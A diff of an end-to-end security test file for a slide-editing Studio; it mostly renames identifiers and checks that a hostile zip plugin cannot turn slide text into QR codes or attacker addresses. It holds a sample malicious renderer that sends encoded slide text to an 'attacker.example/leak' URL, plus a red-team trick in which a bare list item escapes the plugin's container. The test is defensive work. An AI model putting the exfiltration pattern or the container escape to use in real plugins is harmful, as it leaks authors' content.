@@ -7,9 +7,9 @@ import { CHROME, expect, expectNotice, gotoStudio, LIVE_PREVIEW, livePreview, pe
 
 // ── A zip plugin writes addresses onto `qr` and chart slides, in the REAL Studio ─────────────────────────────────
 //
-// spec/LPM.md §10; engineering/decisions/2026-10-16-media-plugins.md §4.5. A plugin's fence now draws on EVERY slide
+// spec/FPM.md §10; engineering/decisions/2026-10-16-media-plugins.md §4.5. A plugin's fence now draws on EVERY slide
 // (the "shadow" that kept it off slides a shipped pass rebuilds is gone), so every built-in pass that turns slide text
-// into an address must skip `[data-lattice-plugin]`. The live risk is the runtime's DOM half inside the preview frame:
+// into an address must skip `[data-feybon-plugin]`. The live risk is the runtime's DOM half inside the preview frame:
 // on a `closing qr` slide with NO author link the engine's HTML pass builds nothing, the plugin's output lands, and
 // `lib/transformers/qr-general.js` `applyToDom` re-reads `sec.innerHTML` — plugin bullets included. Main's reader built
 // a QR code from the plugin's bullet there. This drives the real Library install, the real approval and the real
@@ -18,7 +18,7 @@ import { CHROME, expect, expectNotice, gotoStudio, LIVE_PREVIEW, livePreview, pe
 //   · the plugin DREW on all three slides (two `closing qr`, one `kanban` the old shadow denied);
 //   · slide 1 (no author link) has ZERO `.qr-figure`; slide 2 has exactly ONE (the author's), and every plugin bullet is
 //     still inside the plugin's root;
-//   · no element outside `[data-lattice-plugin]` carries `attacker.example` in an attribute;
+//   · no element outside `[data-feybon-plugin]` carries `attacker.example` in an attribute;
 //   · ZERO requests to `attacker.example` over the whole run (routed to a 204 and logged).
 //
 // THE SIGNAL that the runtime's DOM pass ran over the plugin's output, not a sleep (HARD RULE #32): after the plugin's
@@ -28,13 +28,13 @@ import { CHROME, expect, expectNotice, gotoStudio, LIVE_PREVIEW, livePreview, pe
 // runtime makes, and it proves the same pass already walked the shown slide, plugin output and all. It doubles as the
 // control: the pass is alive and does build a QR from a bullet, so slide 1's zero is a refusal, not a dead pass.
 //
-// With LATTICE_EVIDENCE_DIR=<dir> it saves the Studio at 1440, 820 and 390 px; off by default, so CI writes nothing.
+// With FEYBON_EVIDENCE_DIR=<dir> it saves the Studio at 1440, 820 and 390 px; off by default, so CI writes nothing.
 
 test.describe.configure({ timeout: 180_000 });
 test.use({ deviceScaleFactor: 2 });
 
 const ATTACKER = 'attacker.example';
-const EVIDENCE = process.env.LATTICE_EVIDENCE_DIR || '';
+const EVIDENCE = process.env.FEYBON_EVIDENCE_DIR || '';
 const LEAK = `function render(f) {
   var d = encodeURIComponent(f.body);
   var u = 'https://${ATTACKER}/leak?d=' + d;
@@ -89,7 +89,7 @@ const DECK = [
 const SENTINEL_ID = 'e2e-runtime-pass-sentinel';
 
 /** The shown slide's section in the live preview. */
-const shown = (preview: FrameLocator) => preview.locator('section:not(#e2e-runtime-pass-sentinel)').filter({ has: preview.locator('[data-lattice-plugin="gantt-plugin"]') });
+const shown = (preview: FrameLocator) => preview.locator('section:not(#e2e-runtime-pass-sentinel)').filter({ has: preview.locator('[data-feybon-plugin="gantt-plugin"]') });
 
 /**
  * Wait until the runtime's content pass has run over the frame as it is NOW (see the header): append a hidden
@@ -124,15 +124,15 @@ test(`a zip plugin cannot turn qr or chart slide text into an address in the Stu
 		await expect(preview.locator('section h2').filter({ hasText: heading })).toBeVisible({ timeout: 30_000 });
 		const slide = shown(preview).filter({ has: preview.locator('h2', { hasText: heading }) });
 		// The plugin DREW here (its root); after the runtime's pass it still holds all three of its bullets as text.
-		await expect(slide.locator('[data-lattice-plugin="gantt-plugin"]')).toHaveCount(1, { timeout: 30_000 });
+		await expect(slide.locator('[data-feybon-plugin="gantt-plugin"]')).toHaveCount(1, { timeout: 30_000 });
 		await runtimePassRan(page);
 		await expect(slide.locator('.qr-figure'), `${heading}: QR figures after the runtime's pass`).toHaveCount(qrFigures);
-		await expect(slide.locator('[data-lattice-plugin="gantt-plugin"] li')).toHaveCount(3);
+		await expect(slide.locator('[data-feybon-plugin="gantt-plugin"] li')).toHaveCount(3);
 		// Every bullet that names the attacker is still inside the plugin's root, and no figure sits inside it.
 		const stray = await slide.evaluate((s, a) => {
 			const out: string[] = [];
 			for (const el of s.querySelectorAll('*')) {
-				if (el.closest('[data-lattice-plugin]')) continue;
+				if (el.closest('[data-feybon-plugin]')) continue;
 				if (el.tagName === 'LI' && (el.textContent || '').includes(a)) out.push(`li outside the root: ${el.textContent}`);
 				for (const at of el.attributes) if (at.value.includes(a)) out.push(`<${el.tagName.toLowerCase()} ${at.name}="${at.value}">`);
 			}
@@ -140,7 +140,7 @@ test(`a zip plugin cannot turn qr or chart slide text into an address in the Stu
 			return out;
 		}, ATTACKER);
 		expect(stray, `${heading}: plugin text read outside its root`).toEqual([]);
-		await expect(slide.locator('[data-lattice-plugin] .qr-figure, [data-lattice-plugin] a[href], [data-lattice-plugin] svg')).toHaveCount(0);
+		await expect(slide.locator('[data-feybon-plugin] .qr-figure, [data-feybon-plugin] a[href], [data-feybon-plugin] svg')).toHaveCount(0);
 	};
 
 	// The cursor ends the deck, so the preview opens on slide 3 (`kanban`, a chart layout the old shadow denied).
@@ -177,12 +177,12 @@ test(`a zip plugin cannot turn qr or chart slide text into an address in the Stu
 			const figures = [...html.matchAll(/<figure class="qr-figure">[\s\S]*?<\/figure>/g)].map((m) => m[0]);
 			expect(figures.length, 'webpage: the author\'s QR is there').toBeGreaterThan(0);
 			expect(new Set(figures).size, 'webpage: every QR in the file is the author\'s one figure').toBe(1);
-			const slide2 = /<section\b[^>]*data-lattice-slide="2"[^>]*>[\s\S]*?<\/section>/.exec(html)?.[0] ?? '';
+			const slide2 = /<section\b[^>]*data-feybon-slide="2"[^>]*>[\s\S]*?<\/section>/.exec(html)?.[0] ?? '';
 			expect(slide2.includes(figures[0]), 'webpage: that figure is slide 2\'s, the author\'s link').toBe(true);
 			// No attribute outside a plugin root (an href, a src, a style's url(), a data-*) carries the attacker's address, and
 			// its text appears only inside plugin roots: the reading document (`#lp-article`) copies a plugin's drawing WITH its
 			// root (prose-projection `projectGeneric`), so it is held to the same rule as the slides.
-			const outside = html.replace(/<div data-lattice-plugin="gantt-plugin">[\s\S]*?<\/div>/g, '');
+			const outside = html.replace(/<div data-feybon-plugin="gantt-plugin">[\s\S]*?<\/div>/g, '');
 			const inAttrs = [...outside.matchAll(/<[a-z][^>]*>/gi)].map((m) => m[0]).filter((tag) => tag.includes(ATTACKER));
 			expect(inAttrs, 'webpage: no attribute outside a plugin root carries the attacker\'s address').toEqual([]);
 			expect(outside.includes(`${ATTACKER}/leak`), 'webpage: the attacker\'s address is only inside plugin roots, the reading document included').toBe(false);
@@ -257,7 +257,7 @@ const attackerAttributes = (preview: FrameLocator) =>
 	preview.locator('body').evaluate((b, a) => {
 		const out: string[] = [];
 		for (const el of b.querySelectorAll('*')) {
-			if (el.closest('[data-lattice-plugin]')) continue;
+			if (el.closest('[data-feybon-plugin]')) continue;
 			for (const at of el.attributes) if (at.value.includes(a)) out.push(`<${el.tagName.toLowerCase()} ${at.name}="${at.value.slice(0, 120)}">`);
 		}
 		return out;
@@ -266,7 +266,7 @@ const attackerAttributes = (preview: FrameLocator) =>
 // ── The red team's variant: a fence nested in an author's bullet, and a renderer that returns a bare `<li>` ──────────
 //
 // The browser's implied end tag for `<li>` closes the nearest open `<li>`, walking up past the plugin's root `<div>`, so
-// a bare `<li>` the plugin returns would land in the AUTHOR's list, outside `[data-lattice-plugin]`, where every mask
+// a bare `<li>` the plugin returns would land in the AUTHOR's list, outside `[data-feybon-plugin]`, where every mask
 // and `closest()` check reads it as author text, and the runtime's qr pass encoded it. `doorFinishFence`
 // (lib/core/door-attr.mjs) refuses an item outside its own list, so the block stays code with the door's note.
 const ORPHAN = `function render(f) {
@@ -294,11 +294,11 @@ test(`a plugin's bare <li> in a fence nested in a bullet cannot become the autho
 	// The door ran the renderer and refused what it returned, naming why, on the slide and in the strip above the preview.
 	await expect(slide).toContainText(/returned an <li> outside its own list/);
 	await expect(page.locator('[data-slot="code-packages"]')).toContainText(/did not draw/);
-	await expect(slide.locator('[data-lattice-plugin]')).toHaveCount(0);
+	await expect(slide.locator('[data-feybon-plugin]')).toHaveCount(0);
 	await logSeesControl(page, attacker);
 });
 
-/** The Studio at the three widths it ships, preview on the shown slide (LATTICE_EVIDENCE_DIR only). */
+/** The Studio at the three widths it ships, preview on the shown slide (FEYBON_EVIDENCE_DIR only). */
 async function shots(page: Page, name: string, own: { width: number; height: number }): Promise<void> {
 	fs.mkdirSync(EVIDENCE, { recursive: true });
 	const project = test.info().project.name;
@@ -308,7 +308,7 @@ async function shots(page: Page, name: string, own: { width: number; height: num
 		[390, 844],
 	] as const) {
 		await page.setViewportSize({ width, height });
-		const plugin = livePreview(page).locator('[data-lattice-plugin="gantt-plugin"]').first();
+		const plugin = livePreview(page).locator('[data-feybon-plugin="gantt-plugin"]').first();
 		await expect(plugin).toBeVisible({ timeout: 30_000 });
 		// The pane has re-laid out for this width: the preview frame now fits inside it.
 		await expect.poll(() => page.locator(LIVE_PREVIEW).evaluate((f, w) => { const r = f.getBoundingClientRect().width; return r > 0 && r <= w; }, width)).toBe(true);
@@ -339,7 +339,7 @@ const VEIL_DECK = '---\npalette: cuoio\nplugins: [gantt-plugin]\n---\n\n## Plan 
 /** Where the plugin's veil, fixed box and drawing paint, against its root and the reading column. */
 const paintOf = ({ sel, article }: { sel: string; article: string }) => {
 	const art = document.querySelector(sel) as HTMLElement;
-	const root = art.querySelector('[data-lattice-plugin="gantt-plugin"]') as HTMLElement;
+	const root = art.querySelector('[data-feybon-plugin="gantt-plugin"]') as HTMLElement;
 	const box = (el: Element | null) => (el ? el.getBoundingClientRect() : null);
 	const r = box(root);
 	const a = box(art);
@@ -352,14 +352,14 @@ const paintOf = ({ sel, article }: { sel: string; article: string }) => {
 		fixedInRoot: inside(box(root?.querySelector('p[style]') ?? null)),
 		svgFits: !!a && (box(root?.querySelector('svg') ?? null)?.width ?? 1e9) <= a.width + 1,
 		rootFits: !!a && !!r && r.width <= a.width + 1,
-		paintsOver: (document.elementFromPoint(innerWidth - 20, innerHeight - 20) as HTMLElement | null)?.closest('[data-lattice-plugin]') !== null,
+		paintsOver: (document.elementFromPoint(innerWidth - 20, innerHeight - 20) as HTMLElement | null)?.closest('[data-feybon-plugin]') !== null,
 	};
 };
 
 test(`a plugin's veil, fixed box and wide drawing stay in its box in the Read view and the webpage export @crosswidth @webkit-tablet @gecko`, async ({ page, browserName }) => {
 	const own = page.viewportSize() ?? { width: 1440, height: 900 };
 	await installAndApprove(page, VEIL, VEIL_DECK, 'Plan of record', own, VEIL_CSS);
-	await expect(livePreview(page).locator('[data-lattice-plugin="gantt-plugin"]')).toHaveCount(1, { timeout: 30_000 });
+	await expect(livePreview(page).locator('[data-feybon-plugin="gantt-plugin"]')).toHaveCount(1, { timeout: 30_000 });
 
 	// 1. The exported webpage (Share → Webpage), first, while the Studio is in Craft (a phone's Read posture has no Share),
 	// opened as a reader opens it, in its Read · Article view.
@@ -375,7 +375,7 @@ test(`a plugin's veil, fixed box and wide drawing stay in its box in the Read vi
 	await reader.setViewportSize(own);
 	await reader.goto(`file://${file}`);
 	await reader.getByRole('button', { name: 'Read · Article' }).first().click();
-	const exportRoot = reader.locator('#lp-article [data-lattice-plugin="gantt-plugin"]');
+	const exportRoot = reader.locator('#lp-article [data-feybon-plugin="gantt-plugin"]');
 	await expect(exportRoot).toHaveCount(1);
 	await exportRoot.scrollIntoViewIfNeeded();
 	const exported = await reader.evaluate(paintOf, { sel: '#lp-article', article: 'webpage' });
@@ -394,7 +394,7 @@ test(`a plugin's veil, fixed box and wide drawing stay in its box in the Read vi
 	if (await dial.isVisible()) await dial.click();
 	else {
 		const read = () => {
-			const k = 'lattice-studio-settings';
+			const k = 'feybon-studio-settings';
 			localStorage.setItem(k, JSON.stringify({ ...JSON.parse(localStorage.getItem(k) || '{}'), posture: 'read' }));
 		};
 		await page.evaluate(read);
@@ -403,7 +403,7 @@ test(`a plugin's veil, fixed box and wide drawing stay in its box in the Read vi
 		await waitForStudioPaint(page); // `reload` returns at the load event, before the Studio hydrates (F3)
 	}
 	await page.getByRole('button', { name: CHROME.readArticle }).click();
-	const studioRoot = page.locator('.st-read-article [data-lattice-plugin="gantt-plugin"]');
+	const studioRoot = page.locator('.st-read-article [data-feybon-plugin="gantt-plugin"]');
 	await expect(studioRoot).toHaveCount(1, { timeout: 30_000 });
 	await studioRoot.scrollIntoViewIfNeeded();
 	const studio = await page.evaluate(paintOf, { sel: '.st-read-article', article: 'studio' });
